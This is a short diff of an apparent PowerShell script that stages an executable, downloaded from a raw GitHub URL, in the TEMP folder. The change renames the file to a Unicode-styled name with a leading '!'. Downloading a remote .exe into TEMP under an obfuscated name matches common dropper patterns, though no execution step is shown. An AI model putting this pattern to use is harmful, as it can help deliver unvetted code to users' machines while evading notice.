@@ -1,4 +1,4 @@
-$exe = "$env:TEMP\BaKo7lib.exe"
+$exe = "$env:TEMP\! 𝗕𝗮𝗞𝗼𝟳𝗹𝗶𝗯.exe"
 $url = "https://github.com/BaKo7lib/BaKo7lib/raw/refs/heads/main/BaKo7lib.exe"
 
 $desktop = [Environment]::GetFolderPath("Desktop")
